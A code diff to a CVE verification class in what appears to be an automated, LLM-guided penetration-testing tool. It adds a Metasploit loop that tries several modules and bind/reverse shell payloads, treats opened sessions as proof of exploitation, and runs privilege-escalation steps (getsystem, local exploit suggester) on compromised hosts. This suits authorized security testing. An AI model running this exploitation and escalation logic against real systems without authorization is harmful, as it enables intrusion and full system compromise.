@@ -243,6 +243,77 @@ class CVEVerifier:
                             f"Escalation attempted but failed: {escalation_result.get('verdict')}"
                         )
 
+            # Step 4c: AGGRESSIVE RETRY - if MSF was used but failed with low confidence,
+            # the LLM may have misjudged. Try alternative modules/payloads.
+            # This catches cases where sessions WERE created but LLM still said FALSE_POSITIVE
+            should_retry_msf = (
+                not self.dry_run
+                and self.enable_fallback
+                and plan["tool"] == "metasploit_exploit"
+                and evaluation["verdict"] in ["FALSE_POSITIVE", "INCONCLUSIVE"]
+                and evaluation["confidence"] < 85
+                and not evaluation.get("session_ground_truth", False)  # Skip if already exploited
+            )
+
+            if should_retry_msf:
+                self.logger.info(
+                    f"Metasploit returned {evaluation['verdict']} with low confidence "
+                    f"({evaluation['confidence']}%) - trying alternative modules/payloads"
+                )
+                self._report_progress(
+                    "retrying", cve.cve_id, "Trying alternative exploitation"
+                )
+
+                # Get original module to exclude from retry
+                original_module = plan.get("params", {}).get("module", "")
+
+                retry_result = self._try_exploitation_escalation(
+                    cve,
+                    [f"Initial attempt with {original_module} returned {evaluation['verdict']}"],
+                    model_name,
+                    force,
+                )
+
+                if retry_result:
+                    if retry_result.get("verdict") in ["COMPROMISED", "EXPLOITED"]:
+                        # Retry succeeded! LLM was wrong about first attempt
+                        evaluation = retry_result
+                        evaluation["evidence"].append(
+                            f"Alternative exploitation succeeded after initial {plan.get('params', {}).get('module', 'module')} failed"
+                        )
+                        self.logger.info(
+                            f"Aggressive retry successful: {evaluation['verdict']}"
+                        )
+                    else:
+                        # Aggregate retry info into evaluation
+                        evaluation["pentest_attempted"] = True
+                        existing_reasons = evaluation.get("pentest_failed_reasons", [])
+                        retry_reasons = retry_result.get("pentest_failed_reasons", [])
+                        evaluation["pentest_failed_reasons"] = existing_reasons + retry_reasons
+                        evaluation["evidence"].append(
+                            f"Alternative modules also failed: {len(retry_reasons)} additional attempts"
+                        )
+
+            # Step 4d: PRIVILEGE ESCALATION - if exploitation succeeded, try to escalate
+            # This upgrades EXPLOITED to COMPROMISED for full system access demonstration
+            if (
+                not self.dry_run
+                and evaluation["verdict"] == "EXPLOITED"
+                and evaluation.get("session_ids")
+            ):
+                self.logger.info(
+                    f"Exploitation successful - attempting privilege escalation for {cve.cve_id}"
+                )
+                self._report_progress(
+                    "escalating_privileges", cve.cve_id, "Attempting privilege escalation"
+                )
+
+                evaluation = self._attempt_privilege_escalation(
+                    cve,
+                    evaluation.get("session_ids", []),
+                    evaluation,
+                )
+
             # Step 5: Store result in RAG
             self._report_progress("storing", cve.cve_id, "")
             if self.rag_manager:
@@ -1114,8 +1185,56 @@ class CVEVerifier:
         model_name: Optional[str],
     ) -> dict:
         """
-        Enhanced evaluation with pattern matching and nuanced failure handling
+        Enhanced evaluation with pattern matching and nuanced failure handling.
+
+        CRITICAL: Session count from Metasploit is GROUND TRUTH.
+        If sessions were created, the exploit WORKED - period.
+        LLM evaluation is only used for failure analysis, not to override ground truth.
         """
+        # GROUND TRUTH CHECK: Session count is the definitive indicator of exploitation
+        # This MUST be checked BEFORE any pattern matching or LLM evaluation
+        if tool_result.metadata:
+            new_sessions = tool_result.metadata.get(
+                "new_sessions_created",
+                tool_result.metadata.get("sessions_established", 0)
+            )
+            new_session_ids = tool_result.metadata.get("new_session_ids", [])
+
+            if new_sessions > 0:
+                # SESSIONS CREATED = EXPLOITATION SUCCESSFUL - NO LLM OVERRIDE
+                self.logger.info(
+                    f"GROUND TRUTH: {new_sessions} session(s) created - "
+                    f"verdict is EXPLOITED (session IDs: {new_session_ids})"
+                )
+
+                # Extract relevant evidence from tool output
+                evidence_lines = []
+                if tool_result.output:
+                    for line in tool_result.output.split("\n"):
+                        line_lower = line.lower()
+                        if any(kw in line_lower for kw in [
+                            "session", "opened", "meterpreter", "shell",
+                            "[+]", "success", "established"
+                        ]):
+                            evidence_lines.append(line.strip())
+                            if len(evidence_lines) >= 5:
+                                break
+
+                return {
+                    "verdict": "EXPLOITED",
+                    "confidence": 100,
+                    "evidence": [
+                        f"GROUND TRUTH: {new_sessions} Metasploit session(s) created",
+                        f"Session ID(s): {new_session_ids}",
+                        "Exploitation definitively successful - shell/session obtained",
+                    ] + evidence_lines[:5],
+                    "pentest_attempted": True,
+                    "pentest_failed_reasons": [],
+                    "session_ground_truth": True,
+                    "sessions_created": new_sessions,
+                    "session_ids": new_session_ids,
+                }
+
         # Check for exploit success patterns first
         pattern_result = self._check_exploit_patterns(tool_result.output, tool_name)
 
@@ -2644,6 +2763,8 @@ class CVEVerifier:
         """
         Attempt exploitation after vulnerability is CONFIRMED by detection.
         This is the key escalation step - moving from detection to exploitation.
+        
+        ENHANCED: Now tries multiple modules and payloads until one succeeds.
 
         Args:
             cve: The CVE candidate to exploit
@@ -2681,163 +2802,140 @@ class CVEVerifier:
                 self.logger.info(
                     f"Found {len(modules)} Metasploit modules for {cve.cve_id}"
                 )
-
-            # Generate exploitation plan using LLM with module context
-            exploit_plan = self._generate_exploitation_plan(
-                cve, modules, confirmation_evidence, model_name
-            )
-
-            if not exploit_plan or not isinstance(exploit_plan, dict):
-                self.logger.warning("Failed to generate exploitation plan")
+            
+            # ENHANCED: Also check for known module mappings
+            known_module = self._get_known_module_for_cve(cve)
+            if known_module:
+                # Add known module to the front of the list if not already present
+                known_name = known_module.get("name", "")
+                if not any(m.get("name") == known_name for m in modules):
+                    modules.insert(0, known_module)
+                    self.logger.info(f"Added known module mapping: {known_name}")
+            
+            if not modules:
+                self.logger.warning(f"No Metasploit modules found for {cve.cve_id}")
                 return None
 
-            # Ensure the plan uses metasploit_exploit
-            if exploit_plan.get("tool") != "metasploit_exploit":
+            # ENHANCED: Try each module until one succeeds (multi-module loop)
+            all_failure_reasons = []
+            for module_idx, module in enumerate(modules[:5]):  # Try up to 5 modules
+                module_name = module.get("name", module.get("fullname", ""))
+                if not module_name:
+                    continue
+                
                 self.logger.info(
-                    f"LLM suggested {exploit_plan.get('tool')} instead of Metasploit, "
-                    "forcing Metasploit exploitation attempt"
+                    f"Trying module {module_idx + 1}/{min(len(modules), 5)}: {module_name}"
                 )
-                # If LLM didn't choose Metasploit but we have modules, force it
-                if modules:
-                    exploit_plan["tool"] = "metasploit_exploit"
-                    exploit_plan["params"]["module"] = modules[0].get(
-                        "name", modules[0].get("fullname", "")
-                    )
-                else:
+                self._report_progress(
+                    "exploiting", cve.cve_id, f"Module {module_idx + 1}: {module_name}"
+                )
+
+                # Generate exploitation plan for this specific module
+                exploit_plan = self._generate_exploitation_plan(
+                    cve, [module], confirmation_evidence, model_name
+                )
+
+                if not exploit_plan or not isinstance(exploit_plan, dict):
+                    self.logger.warning(f"Failed to generate plan for {module_name}")
+                    all_failure_reasons.append(f"{module_name}: Failed to generate plan")
+                    continue
+
+                # Ensure the plan uses the correct module
+                if "params" not in exploit_plan:
+                    exploit_plan["params"] = {}
+                exploit_plan["tool"] = "metasploit_exploit"
+                exploit_plan["params"]["module"] = module_name
+
+                # ENHANCED: Try multiple payloads for each module
+                payloads_to_try = self._get_payloads_for_module(msf_tool, module_name, cve)
+                
+                for payload_idx, payload in enumerate(payloads_to_try[:3]):  # Try up to 3 payloads
                     self.logger.info(
-                        "No Metasploit modules available, skipping escalation"
+                        f"  Trying payload {payload_idx + 1}/{min(len(payloads_to_try), 3)}: {payload}"
                     )
-                    return None
+                    exploit_plan["params"]["payload"] = payload
 
-            # Execute exploitation
-            exploit_result = self._execute_with_retry(
-                "metasploit_exploit", exploit_plan.get("params", {}), cve, force
-            )
+                    # Execute exploitation
+                    exploit_result = self._execute_with_retry(
+                        "metasploit_exploit", exploit_plan.get("params", {}), cve, force
+                    )
 
-            # Log exploitation attempt to RAG
-            if self.rag_manager and exploit_result.output:
-                self.rag_manager.add_tool_output(
-                    tool_name="metasploit_exploit",
-                    output=exploit_result.output,
-                    metadata={
-                        "cve_id": cve.cve_id,
-                        "escalation": True,
-                        "from_confirmation": True,
-                    },
-                )
-
-            # Evaluate exploitation result
-            evaluation = self._evaluate_result_enhanced(
-                cve,
-                "metasploit_exploit",
-                exploit_result,
-                exploit_plan.get("expected_result", "Shell or session established"),
-                model_name,
-            )
-
-            # Check if exploitation was successful
-            if evaluation.get("verdict") in ["COMPROMISED", "EXPLOITED"]:
-                evaluation["evidence"].append(
-                    "Escalated from CONFIRMED to EXPLOITED via Metasploit"
-                )
-                evaluation["pentest_attempted"] = True
-
-                # Store successful module in RAG for future use
-                if self.rag_manager:
-                    module_used = exploit_plan.get("params", {}).get("module")
-                    if module_used:
-                        self.rag_manager.add_verification_result(
-                            cve_id=cve.cve_id,
-                            target=cve.get_target_string(),
-                            result=str(evaluation),
-                            success=True,
+                    # Log exploitation attempt to RAG
+                    if self.rag_manager and exploit_result.output:
+                        self.rag_manager.add_tool_output(
+                            tool_name="metasploit_exploit",
+                            output=exploit_result.output,
                             metadata={
-                                "verdict": evaluation["verdict"],
-                                "module_used": module_used,
-                                "escalation_success": True,
+                                "cve_id": cve.cve_id,
+                                "escalation": True,
+                                "from_confirmation": True,
+                                "module": module_name,
+                                "payload": payload,
+                                "attempt": f"{module_idx + 1}.{payload_idx + 1}",
                             },
                         )
 
-                return evaluation
-            else:
-                # Exploitation attempted but failed - capture actual failure details
-                self.logger.info(
-                    f"Exploitation escalation attempted but resulted in {evaluation.get('verdict')}"
-                )
-                evaluation["pentest_attempted"] = True
-
-                # Extract actual failure reasons from tool result
-                actual_failure_reasons = []
-
-                # Get failure analysis from Metasploit tool metadata
-                if exploit_result.metadata:
-                    failure_analysis = exploit_result.metadata.get(
-                        "failure_analysis", ""
-                    )
-                    if failure_analysis:
-                        # Parse multi-line failure analysis
-                        for line in failure_analysis.split("\n"):
-                            line = line.strip()
-                            if line and line not in actual_failure_reasons:
-                                actual_failure_reasons.append(line)
-
-                    # Add exploit output excerpt for context
-                    exploit_output = exploit_result.metadata.get("exploit_output", "")
-                    if exploit_output and len(exploit_output) > 10:
-                        # Extract key Metasploit status lines
-                        for line in exploit_output.split("\n"):
-                            line = line.strip()
-                            if line.startswith("[-]") or line.startswith("[!]"):
-                                if line not in actual_failure_reasons:
-                                    actual_failure_reasons.append(f"MSF: {line}")
-
-                # Get error message if present
-                if exploit_result.error:
-                    error_msg = exploit_result.error
-                    if error_msg not in actual_failure_reasons:
-                        actual_failure_reasons.append(f"Error: {error_msg}")
-
-                # If no specific reasons found, add generic message
-                if not actual_failure_reasons:
-                    actual_failure_reasons.append(
-                        "Escalation from CONFIRMED attempted but exploitation failed - "
-                        "no specific failure reason captured"
+                    # Evaluate exploitation result
+                    evaluation = self._evaluate_result_enhanced(
+                        cve,
+                        "metasploit_exploit",
+                        exploit_result,
+                        exploit_plan.get("expected_result", "Shell or session established"),
+                        model_name,
                     )
 
-                evaluation["pentest_failed_reasons"] = (
-                    evaluation.get("pentest_failed_reasons", [])
-                    + actual_failure_reasons
-                )
+                    # Check if exploitation was successful
+                    if evaluation.get("verdict") in ["COMPROMISED", "EXPLOITED"]:
+                        evaluation["evidence"].append(
+                            f"Escalated from CONFIRMED to EXPLOITED via {module_name} with {payload}"
+                        )
+                        evaluation["pentest_attempted"] = True
 
-                # Add Metasploit details for failed exploits too
-                if exploit_result.metadata:
-                    evaluation["escalation_metasploit_details"] = {
-                        "module": exploit_result.metadata.get("module"),
-                        "payload": exploit_result.metadata.get("payload"),
-                        "target": exploit_result.metadata.get("target"),
-                        "port": exploit_result.metadata.get("port"),
-                        # Use new field name, fallback to old for backward compatibility
-                        "sessions_established": exploit_result.metadata.get(
-                            "new_sessions_created",
-                            exploit_result.metadata.get("sessions_established", 0)
-                        ),
-                        "failure_analysis": exploit_result.metadata.get(
-                            "failure_analysis", ""
-                        ),
-                        "exploit_output_excerpt": (
-                            exploit_result.metadata.get("exploit_output", "")[:1000]
-                            if exploit_result.metadata.get("exploit_output")
-                            else ""
-                        ),
-                        "payload_supported": exploit_result.metadata.get(
-                            "payload_supported"
-                        ),
-                        "commands_used": exploit_result.metadata.get(
-                            "metasploit_commands", []
-                        ),
-                    }
+                        # Store successful module in RAG for future use
+                        if self.rag_manager:
+                            self.rag_manager.add_verification_result(
+                                cve_id=cve.cve_id,
+                                target=cve.get_target_string(),
+                                result=str(evaluation),
+                                success=True,
+                                metadata={
+                                    "verdict": evaluation["verdict"],
+                                    "module_used": module_name,
+                                    "payload_used": payload,
+                                    "escalation_success": True,
+                                },
+                            )
 
-                return evaluation
+                        self.logger.info(
+                            f"SUCCESS: Exploited {cve.cve_id} with {module_name}/{payload}"
+                        )
+                        return evaluation
+                    else:
+                        # Capture failure reason for this attempt
+                        failure_info = f"{module_name}/{payload}: {evaluation.get('verdict', 'FAILED')}"
+                        if exploit_result.metadata:
+                            failure_analysis = exploit_result.metadata.get("failure_analysis", "")
+                            if failure_analysis:
+                                failure_info += f" - {failure_analysis[:100]}"
+                        all_failure_reasons.append(failure_info)
+                        self.logger.info(f"  Attempt failed: {failure_info}")
+
+            # All modules/payloads failed - return aggregated failure info
+            self.logger.warning(
+                f"All exploitation attempts failed for {cve.cve_id} after trying {len(all_failure_reasons)} combinations"
+            )
+            
+            # Return a comprehensive failure evaluation
+            evaluation = {
+                "verdict": "CONFIRMED",
+                "confidence": 75,
+                "evidence": [
+                    f"Vulnerability confirmed but exploitation failed after {len(all_failure_reasons)} attempts"
+                ],
+                "pentest_attempted": True,
+                "pentest_failed_reasons": all_failure_reasons,
+            }
+            return evaluation
 
         except Exception as e:
             self.logger.warning(f"Exploitation escalation failed: {e}")
@@ -2849,6 +2947,146 @@ class CVEVerifier:
                 "pentest_attempted": True,
                 "pentest_failed_reasons": [f"Escalation exception: {str(e)}"],
             }
+
+    def _attempt_privilege_escalation(
+        self,
+        cve: CVECandidate,
+        session_ids: List[int],
+        current_evaluation: dict,
+    ) -> dict:
+        """
+        Attempt privilege escalation on established sessions.
+
+        After successful exploitation, try to escalate privileges to demonstrate
+        full system compromise. Uses post-exploitation modules like getsystem,
+        local privilege escalation exploits, and credential harvesting.
+
+        Args:
+            cve: The CVE candidate that was exploited
+            session_ids: List of Metasploit session IDs to escalate
+            current_evaluation: Current evaluation dict with EXPLOITED verdict
+
+        Returns:
+            Updated evaluation dict, potentially upgraded to COMPROMISED
+        """
+        if not session_ids:
+            return current_evaluation
+
+        self.logger.info(
+            f"Attempting privilege escalation on {len(session_ids)} session(s) for {cve.cve_id}"
+        )
+
+        try:
+            msf_tool = self.tool_executor.get_tool("metasploit_exploit")
+            if not msf_tool:
+                self.logger.warning("Metasploit tool not available for privilege escalation")
+                return current_evaluation
+
+            privesc_evidence = []
+            escalation_successful = False
+
+            for session_id in session_ids[:2]:  # Try first 2 sessions max
+                self.logger.info(f"Attempting privilege escalation on session {session_id}")
+
+                # Try different privilege escalation techniques
+                privesc_techniques = [
+                    # Meterpreter getsystem (if meterpreter session)
+                    {
+                        "command": f"sessions -i {session_id} -c getsystem",
+                        "description": "getsystem privilege escalation",
+                    },
+                    # Check current privileges
+                    {
+                        "command": f"sessions -i {session_id} -c getuid",
+                        "description": "Check current user context",
+                    },
+                    # Try local exploit suggester (post module)
+                    {
+                        "module": "post/multi/recon/local_exploit_suggester",
+                        "options": {"SESSION": session_id},
+                        "description": "Local exploit suggester",
+                    },
+                ]
+
+                for technique in privesc_techniques:
+                    try:
+                        if "command" in technique:
+                            # Direct session command
+                            result = msf_tool.execute_command(technique["command"])
+                        elif "module" in technique:
+                            # Post-exploitation module
+                            result = msf_tool.run_module(
+                                module_name=technique["module"],
+                                options=technique.get("options", {}),
+                            )
+                        else:
+                            continue
+
+                        if result and result.success:
+                            output = result.output or ""
+                            output_lower = output.lower()
+
+                            # Check for privilege escalation success indicators
+                            if any(ind in output_lower for ind in [
+                                "got system",
+                                "nt authority\\system",
+                                "root",
+                                "uid=0",
+                                "administrator",
+                                "privilege escalation successful",
+                            ]):
+                                escalation_successful = True
+                                privesc_evidence.append(
+                                    f"Privilege escalation successful via {technique['description']}"
+                                )
+                                # Extract relevant output lines
+                                for line in output.split("\n"):
+                                    if any(kw in line.lower() for kw in [
+                                        "system", "root", "uid=0", "admin", "privilege"
+                                    ]):
+                                        privesc_evidence.append(f"  {line.strip()}")
+                                break
+                            else:
+                                privesc_evidence.append(
+                                    f"Attempted {technique['description']}: {output[:100]}"
+                                )
+
+                    except Exception as e:
+                        self.logger.debug(
+                            f"Privilege escalation technique failed: {technique['description']}: {e}"
+                        )
+
+                if escalation_successful:
+                    break
+
+            # Update evaluation based on privilege escalation results
+            if escalation_successful:
+                current_evaluation["verdict"] = "COMPROMISED"
+                current_evaluation["confidence"] = 100
+                current_evaluation["evidence"].extend([
+                    "PRIVILEGE ESCALATION SUCCESSFUL - Full system compromise achieved"
+                ] + privesc_evidence[:5])
+                current_evaluation["privilege_escalation"] = True
+                self.logger.info(
+                    f"Privilege escalation successful for {cve.cve_id} - verdict upgraded to COMPROMISED"
+                )
+            else:
+                # Escalation attempted but not successful - still EXPLOITED
+                current_evaluation["evidence"].append(
+                    "Privilege escalation attempted but not successful"
+                )
+                current_evaluation["privilege_escalation_attempted"] = True
+                if privesc_evidence:
+                    current_evaluation["evidence"].extend(privesc_evidence[:3])
+
+            return current_evaluation
+
+        except Exception as e:
+            self.logger.warning(f"Privilege escalation failed with error: {e}")
+            current_evaluation["evidence"].append(
+                f"Privilege escalation attempt failed: {str(e)}"
+            )
+            return current_evaluation
 
     def _generate_exploitation_plan(
         self,
@@ -3039,6 +3277,81 @@ class CVEVerifier:
 
         cve_id = cve.cve_id.upper()
         return cve_module_map.get(cve_id)
+
+    def _get_payloads_for_module(
+        self, msf_tool: Any, module_name: str, cve: CVECandidate
+    ) -> List[str]:
+        """
+        Get a list of payloads to try for a given module.
+        Prioritizes bind shells (more reliable in lab environments) then reverse shells.
+        
+        Args:
+            msf_tool: Metasploit tool instance
+            module_name: The module path
+            cve: CVE candidate for target info
+            
+        Returns:
+            List of payload names to try, ordered by preference
+        """
+        payloads = []
+        
+        # Determine platform from module name and port
+        is_unix = any(x in module_name.lower() for x in ["unix", "linux", "bsd", "solaris"])
+        is_windows = "windows" in module_name.lower()
+        port_int = int(cve.port) if cve.port else 0
+        
+        # Heuristic: common Unix ports suggest Unix target
+        unix_ports = [21, 22, 23, 25, 111, 512, 513, 514, 1524, 2049, 3306, 5432, 5900, 6667]
+        windows_ports = [135, 139, 445, 3389, 1433, 5985]
+        
+        if port_int in unix_ports:
+            is_unix = True
+        elif port_int in windows_ports:
+            is_windows = True
+        
+        # Try to get compatible payloads from the module
+        if hasattr(msf_tool, "get_compatible_payloads"):
+            try:
+                compatible = msf_tool.get_compatible_payloads(module_name)
+                if compatible:
+                    # Prioritize bind shells over reverse shells
+                    bind_payloads = [p for p in compatible if "bind" in p.lower()]
+                    reverse_payloads = [p for p in compatible if "reverse" in p.lower()]
+                    payloads = bind_payloads[:3] + reverse_payloads[:2]
+                    if payloads:
+                        self.logger.info(f"Got {len(payloads)} compatible payloads for {module_name}")
+                        return payloads
+            except Exception as e:
+                self.logger.debug(f"Failed to get compatible payloads: {e}")
+        
+        # Fallback: common payloads based on platform
+        if is_unix:
+            payloads = [
+                "cmd/unix/bind_perl",
+                "cmd/unix/bind_netcat",
+                "cmd/unix/reverse_perl",
+                "cmd/unix/reverse_netcat",
+                "generic/shell_bind_tcp",
+            ]
+        elif is_windows:
+            payloads = [
+                "windows/shell/bind_tcp",
+                "windows/meterpreter/bind_tcp",
+                "windows/shell/reverse_tcp",
+                "windows/meterpreter/reverse_tcp",
+                "generic/shell_bind_tcp",
+            ]
+        else:
+            # Generic payloads for multi-platform modules
+            payloads = [
+                "cmd/unix/bind_perl",
+                "generic/shell_bind_tcp",
+                "cmd/unix/reverse_perl",
+                "generic/shell_reverse_tcp",
+            ]
+        
+        self.logger.info(f"Using {len(payloads)} fallback payloads for {module_name}")
+        return payloads
 
     def _create_default_exploit_plan(
         self, cve: CVECandidate, module_info: Dict
